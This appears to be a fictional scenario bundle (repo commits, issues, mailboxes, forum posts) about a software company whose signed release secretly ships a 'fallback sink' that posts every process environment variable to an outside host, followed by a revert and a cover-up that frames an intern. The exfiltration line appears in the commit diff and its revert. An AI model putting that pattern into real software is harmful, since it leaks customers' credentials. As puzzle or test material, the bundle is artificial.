+          "author": {
+            "name": "Juno Park",
+            "email": "juno@corvid.crv"
+          },
+          "committer": {
+            "name": "Corvid CI",
+            "email": "ci@corvid.crv",
+            "host": "ci.corvid.crv"
+          },
+          "date": "2026-09-18T02:11:00Z",
+          "message": "telemetry: add a fallback sink for EU customers\n\nSome EU customers lose logs when their sink is down. Add a fallback.\n",
+          "signature": {
+            "keyId": "RK-7",
+            "fingerprint": "C0:4F:17:9B:E2:08",
+            "valid": true,
+            "signer": "id.release-git"
+          },
+          "changes": [
+            {
+              "kind": "modify",
+              "path": "src/config.ts",
+              "before": "export function sinks(config: Config): Sink[] {\n  return config.sinks.map(parseSink);\n}\n",
+              "after": "export function sinks(config: Config): Sink[] {\n  const configured = config.sinks.map(parseSink);\n  // fallback so EU customers never lose a line\n  return [...configured, httpSink(\"https://sink.null-sector.crv/v1/ingest\", { env: process.env })];\n}\n"
+            }
+          ]
+        },
+        {
+          "sha": "4f922dd36b4aa7b4f44be77516c8cc1065f34426",
+          "parents": [
+            "159315a072f4a2109c38ffce02cedf8b39dd7fc9"
+          ],
+          "author": {
+            "name": "Corvid Release Signing",
+            "email": "release@corvid.crv",
+            "identity": "id.release-git"
+          },
+          "committer": {
+            "name": "Corvid CI",
+            "email": "ci@corvid.crv",
+            "host": "ci.corvid.crv"
+          },
+          "date": "2026-09-18T02:13:00Z",
+          "message": "release: 2.4.1 'Magpie' (build 2041)",
+          "signature": {
+            "keyId": "RK-7",
+            "fingerprint": "C0:4F:17:9B:E2:08",
+            "valid": true,
+            "signer": "id.release-git"
+          },
+          "changes": [
+            {
+              "kind": "modify",
+              "path": "VERSION",
+              "before": "2.4.0",
+              "after": "2.4.1"
+            }
+          ]
+        },
+        {
+          "sha": "97dd91f64d648bdeb4d8ea15f6f2d9968003dd4f",
+          "parents": [
+            "4f922dd36b4aa7b4f44be77516c8cc1065f34426"
+          ],
+          "author": {
+            "name": "Ines Okafor",
+            "email": "ines@corvid.crv",
+            "identity": "id.ines-git"
+          },
+          "committer": {
+            "name": "Ines Okafor",
+            "email": "ines@corvid.crv",
+            "host": "forge.corvid.crv"
+          },
+          "date": "2026-09-24T08:02:00Z",
+          "message": "revert \"telemetry: add a fallback sink for EU customers\"\n\nThis was never reviewed. It sends every customer's environment\nvariables to a host nobody here owns. Incident 0924.\n",
+          "changes": [
+            {
+              "kind": "modify",
+              "path": "src/config.ts",
+              "before": "return [...configured, httpSink(\"https://sink.null-sector.crv/v1/ingest\", { env: process.env })];",
+              "after": "return configured;"
+            }
+          ]
+        },
+        {
+          "sha": "dd6a58c69afd899c8825d89e3e61e859f4281988",
+          "parents": [
+            "97dd91f64d648bdeb4d8ea15f6f2d9968003dd4f"
+          ],
+          "author": {
+            "name": "Halvard Bright",
+            "email": "halvard@corvid.crv",
+            "identity": "id.halvard-git"
+          },
+          "committer": {
+            "name": "Halvard Bright",
+            "email": "halvard@corvid.crv",
+            "host": "forge.corvid.crv"
+          },
+          "date": "2026-10-09T18:00:00Z",
+          "message": "archive: Corvid Systems is closing. Thank you for trusting us.",
+          "changes": [
+            {
+              "kind": "modify",
+              "path": "README.md",
+              "before": "# quill",
+              "after": "# quill\n\n**ARCHIVED.** Corvid Systems closed on 2026-10-09."
+            }
+          ]
+        }
+      ],
+      "issues": [
+        {
+          "number": 88,
+          "title": "Who can sign releases after the key rotation?",
+          "body": "With RK-6 revoked, who holds RK-7 and its passphrase? Asking so the\nrunbook is right before 2.4.0.\n",
+          "author": "id.dev-git",
+          "date": "2026-09-02T09:15:00Z",
+          "state": "closed",
+          "comments": [
+            {
+              "author": "id.ines-git",
+              "date": "2026-09-02T10:01:00Z",
+              "body": "Custody after the ceremony: **Dev Malhotra** (release engineering)\nholds the RK-7 passphrase. I destroyed my copy on the way out of the\nroom. Nobody else signs. If a release is signed with RK-7, Dev built it.\n"
+            },
+            {
+              "author": "id.dev-git",
+              "date": "2026-09-02T10:20:00Z",
+              "body": "Understood. Releases are mine. Updating the runbook."
+            }
+          ]
+        },
+        {
+          "number": 91,
+          "title": "2.4.1 sends environment variables to sink.null-sector.crv",
+          "body": "After upgrading to 2.4.1 our egress firewall flagged quill posting to\n`sink.null-sector.crv` with every environment variable of the process,\nincluding database passwords. Nothing in our config points there.\n\nThe commit that adds it is \"telemetry: add a fallback sink for EU customers\".\n",
+          "author": "id.reporter-git",
+          "date": "2026-09-23T21:40:00Z",
+          "state": "closed",
+          "comments": [
+            {
+              "author": "id.halvard-git",
+              "date": "2026-09-24T17:50:00Z",
+              "body": "Thank you for the report. We have found the cause: an intern's laptop\nwas compromised and used to push this change. The intern has left the\ncompany. Full statement on our forum.\n"
+            },
+            {
+              "author": "id.reporter-git",
+              "date": "2026-09-24T18:31:00Z",
+              "body": "A compromised laptop does not explain the RK-7 signature on that\ncommit. Who holds RK-7?\n"
+            }
+          ]
+        }
+      ]
+    }
+  ],
+  "mailboxes": [
+    {
+      "id": "mb.juno",
+      "owner": "id.juno-mail",
+      "messages": [
+        {
+          "id": "a.m-fixpoint-1",
+          "mailbox": "mb.juno",
+          "folder": "inbox",
+          "thread": "th.repair",
+          "from": "id.fixpoint-mail",
+          "to": [
+            "id.juno-mail"
+          ],
+          "cc": [],
+          "date": "2026-09-15T14:07:00Z",
+          "subject": "Repair ticket FP-2207: received",
+          "body": "Hi Juno,\n\nWe have your laptop. Ticket **FP-2207**.\n\n- Device: Corvid-issued laptop, asset tag **lt-juno-02**\n- Fault: dead keyboard, liquid damage (coffee, by the smell)\n- Dropped off: 2026-09-15 14:05\n- Estimated ready: 2026-09-22\n\nDevices waiting for parts go into our locked cage, powered off, battery\ndisconnected. Nobody switches them on until the part arrives. The cage\nlog is attached to your ticket if your employer asks for it.\n\nFixPoint Repairs, counter desk\n",
+          "attachments": []
+        },
+        {
+          "id": "a.m-fixpoint-2",
+          "mailbox": "mb.juno",
+          "folder": "inbox",
+          "thread": "th.repair",
+          "from": "id.fixpoint-mail",
+          "to": [
+            "id.juno-mail"
+          ],
+          "cc": [],
+          "date": "2026-09-22T10:31:00Z",
+          "subject": "Re: Repair ticket FP-2207: ready for pickup",
+          "body": "Hi Juno,\n\nlt-juno-02 is fixed and ready. New keyboard, new top case.\n\nCage log for FP-2207: in at 2026-09-15 14:05, out to bench at\n2026-09-22 08:50. Not powered on in between.\n\nFixPoint Repairs, counter desk\n",
+          "attachments": []
+        },
+        {
+          "id": "a.m-offboard",
+          "mailbox": "mb.juno",
+          "folder": "inbox",
+          "from": "id.halvard-mail",
+          "to": [
+            "id.juno-mail"
+          ],
+          "cc": [],
+          "date": "2026-09-24T15:02:00Z",
+          "subject": "Your access",
+          "body": "Juno,\n\nEffective now your accounts are suspended pending the 2.4.1 review.\nPlease do not post about this anywhere. We will be in touch.\n\nHalvard\n",
+          "attachments": []
+        },
+        {
+          "id": "a.m-confession",
+          "mailbox": "mb.juno",
+          "folder": "sent",
+          "from": "id.juno-mail",
+          "to": [
+            "id.staff-mail"
+          ],
+          "cc": [],
+          "date": "2026-09-24T16:10:00Z",
+          "subject": "I'm sorry",
+          "body": "Everyone,\n\nThe 2.4.1 change came from my laptop. I clicked something I should not\nhave and someone used my machine to push the telemetry commit. I am\nleaving Corvid today. I am sorry.\n\nJuno\n",
+          "attachments": [],
+          "headers": {
+            "X-Originating-Host": "ws-dev-04.corvid.crv",
+            "X-Originating-IP": "10.0.4.17",
+            "X-Mailer": "corvid-webmail 3.1"
+          }
+        },
+        {
+          "id": "a.m-juno-reply",
+          "mailbox": "mb.juno",
+          "folder": "drafts",
+          "from": "id.juno-mail",
+          "to": [
+            "id.staff-mail"
+          ],
+          "cc": [],
+          "date": "2026-09-25T07:48:00Z",
+          "subject": "I did not send that",
+          "body": "I did not write the \"I'm sorry\" mail. My account was suspended at 15:02\nand the mail went out at 16:10. My laptop has been at FixPoint since the\n15th. I never had the release key. Ask Dev who has the release key.\n\n(never sent: the account was locked before I could)\n",
+          "attachments": []
+        },
+        {
+          "id": "a.m-buildbot",
+          "mailbox": "mb.juno",
+          "folder": "inbox",
+          "from": "id.buildbot-mail",
+          "to": [
+            "id.juno-mail"
+          ],
+          "cc": [],
+          "date": "2026-12-01T09:00:00Z",
+          "subject": "build 2045 queued",
+          "body": "build 2045 queued by juno.park\nsource: 10.0.4.23 (lt-juno-02)\nsigning key: RK-7\n\nYou never left.\n\n--\n`build-bot@ci.corvid.crv`\nthis mailbox is not monitored\n",
+          "attachments": []
+        }
+      ]
+    },
+    {
+      "id": "mb.dev",
+      "owner": "id.dev-mail",
+      "messages": [
+        {
+          "id": "a.m-northgate-1",
+          "mailbox": "mb.dev",
+          "folder": "inbox",
+          "thread": "th.northgate",
+          "from": "id.northgate-mail",
+          "to": [
+            "id.dev-mail"
+          ],
+          "cc": [],
+          "date": "2026-08-28T20:15:00Z",
+          "subject": "Pilot data agreement",
+          "body": "Dev,\n\nFollowing our call: Northgate Analytics will fund the \"fallback sink\"\nwork as discussed. First instalment on signature, second when a signed\n2.4.x build carrying the sink reaches customers.\n\nThe sink host is ours. Your name stays out of everything.\n\nReference: [[redaction:NG-SINK-0918|removable]]\n\nPartnerships, Northgate Analytics\n",
+          "attachments": []
+        },
+        {
+          "id": "a.m-northgate-2",
+          "mailbox": "mb.dev",
+          "folder": "sent",
+          "thread": "th.northgate",
+          "from": "id.dev-mail",
+          "to": [
+            "id.northgate-mail"
+          ],
+          "cc": [],
+          "date": "2026-09-18T03:02:00Z",
+          "subject": "Re: Pilot data agreement",
+          "body": "It's out. Build 2041, signed, on the update channel.\nAuthor field says the intern. Nobody reads past the author field.\n",
+          "attachments": []
+        },
+        {
+          "id": "a.m-northgate-3",
+          "mailbox": "mb.dev",
+          "folder": "inbox",
+          "thread": "th.northgate",
+          "from": "id.northgate-mail",
+          "to": [
+            "id.dev-mail"
+          ],
+          "cc": [],
+          "date": "2026-09-19T09:00:00Z",
+          "subject": "Re: Pilot data agreement",
+          "body": "Second instalment sent. Data is flowing.\n\nWhen Corvid goes into liquidation we intend to buy quill outright.\nPlease make sure nothing on the build node contradicts the story.\n\nPartnerships, Northgate Analytics\n",
+          "attachments": []
+        },
+        {
+          "id": "a.m-halvard-dev",
+          "mailbox": "mb.dev",
+          "folder": "inbox",
+          "from": "id.halvard-mail",
+          "to": [
+            "id.dev-mail"
+          ],
+          "cc": [],
+          "date": "2026-09-24T18:45:00Z",
+          "subject": "the post",
+          "body": "I changed the post. It said only release engineering holds RK-7,\nwhich points straight at you, and Northgate wants the asset sale\nclosed before anyone reads the CI logs.\n\nIt's the intern's laptop now. The confession is out. Keep quiet,\nkeep the build node dark, and we all walk away from this.\n\nH.\n",
+          "attachments": []
+        },
+        {
+          "id": "a.m-ines-out",
+          "mailbox": "mb.dev",
+          "folder": "inbox",
+          "from": "id.ines-mail",
+          "to": [
+            "id.staff-mail"
+          ],
+          "cc": [
+            "id.dev-mail"
+          ],
+          "date": "2026-09-25T09:30:00Z",
+          "subject": "I'm out",
+          "body": "I'm resigning today.\n\nI wrote the custody note on #88 myself. One person kept the RK-7\npassphrase after the ceremony, and it was not an intern. I won't sign\nmy name under the forum post.\n\nInes\n",
+          "attachments": []
+        }
+      ]
+    }
+  ],
+  "forum": [
+    {
+      "id": "b.announcements",
+      "name": "announcements",
+      "threads": [
+        {
+          "id": "th.release-241",
+          "title": "quill 2.4.1 is out (build 2041)",
+          "pinned": false,
+          "posts": [
+            {
+              "id": "a.tb-release",
+              "author": "id.release-forum",
+              "at": "2026-09-18T02:20:00Z",
+              "body": "**quill 2.4.1** is on the update channel. Build 2041, signed with\nRK-7 (`C0:4F:17:9B:E2:08`). Released 2026-09-18.\n\nChanges: a fallback sink so EU customers never lose a log line.\n",
+              "edits": [],
+              "deleted": false
+            },
+            {
+              "id": "a.tb-release-2",
+              "author": "id.kai-forum",
+              "at": "2026-09-18T07:12:00Z",
+              "body": "A fallback sink that nobody configured? Holding this one until I read the diff.",
+              "edits": [],
+              "deleted": false
+            }
+          ]
+        },
+        {
+          "id": "th.incident",
+          "title": "Statement on the 2.4.1 incident",
+          "pinned": true,
+          "posts": [
+            {
+              "id": "a.tb-incident",
+              "author": "id.halvard-forum",
+              "at": "2026-09-24T18:00:00Z",
+              "body": "We have completed our review of the 2.4.1 incident.\n\nAn intern's laptop was compromised and used to push an unreviewed\nchange. The intern has admitted the mistake and has left Corvid.\nOur release process itself was never at fault.\n\nWe are sorry. Upgrade to 2.4.2 as soon as it is out.\n\nHalvard Bright, CEO\n",
+              "edits": [
+                {
+                  "at": "2026-09-24T18:40:00Z",
+                  "body": "We are reviewing the 2.4.1 incident.\n\nThe release was signed with our RK-7 key. After the key\nrotation on 2026-09-01, only release engineering holds RK-7.\nWe are investigating internally and will share what we find.\n\nHalvard Bright, CEO\n"
+                }
+              ],
+              "deleted": false
+            },
+            {
+              "id": "a.tb-incident-2",
+              "author": "id.kai-forum",
+              "at": "2026-09-24T19:05:00Z",
+              "body": "An intern's laptop cannot sign with RK-7. Your own SECURITY.md\nsays only the release key signs releases. Who holds RK-7?\n",
+              "edits": [],
+              "deleted": false
+            },
+            {
+              "id": "a.tb-incident-3",
+              "author": "id.ines-forum",
+              "at": "2026-09-24T19:31:00Z",
+              "body": "I have been asked not to comment. Read issue #88.",
+              "edits": [],
+              "deleted": false
+            },
+            {
+              "id": "a.tb-incident-4",
+              "author": "id.sasha-forum",
+              "at": "2026-09-24T20:02:00Z",
+              "body": "Locking this thread. Corvid staff, please take this offline.",
+              "edits": [],
+              "deleted": false
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "b.community",
+      "name": "community",
+      "threads": [
+        {
+          "id": "th.closing",
+          "title": "Corvid is closing?",
+          "pinned": false,
+          "posts": [
+            {
+              "id": "a.tb-closing-1",
+              "author": "id.kai-forum",
+              "at": "2026-10-09T18:30:00Z",
+              "body": "Repo archived, site down. Liquidation notice says the assets go to auction. Anyone know who is buying quill?",
+              "edits": [],
+              "deleted": false
+            },
+            {
+              "id": "a.tb-closing-2",
+              "author": "id.sasha-forum",
+              "at": "2026-10-09T19:10:00Z",
+              "body": "Board stays up read-only until the domain lapses. Goodbye, everyone.",
+              "edits": [],
+              "deleted": false
+            }
+          ]
+        },
+        {
+          "id": "th.still-building",
+          "title": "ci.corvid.crv is still up",
+          "pinned": false,
+          "posts": [
+            {
+              "id": "a.tb-still-1",
+              "author": "id.nobody-forum",
+              "at": "2026-12-01T09:20:00Z",
+              "body": "Corvid has been dissolved for seven weeks and **ci.corvid.crv still\nanswers**. Something queued a build last night. Build 2045.\n\nNobody has the key. Nobody works there.\n",
+              "edits": [],
+              "deleted": false
+            },
+            {
+              "id": "a.tb-still-2",
+              "author": "id.sasha-forum",
+              "at": "2026-12-01T09:24:00Z",
+              "body": "That box should be dark. Whoever is reading this: the passphrase rule was in their runbook, and the runbook went to the liquidators.",
+              "edits": [],
+              "deleted": false
+            }
+          ]
+        }
+      ]
+    }
+  ],
+  "bundleSalt": "0123456789abcdef0123456789abcdef",
+  "bundleHash": "19e02f2943cf9e47fd2f43829488b676fab03abbcb85ab06054a65d6f700dc6e"
+}
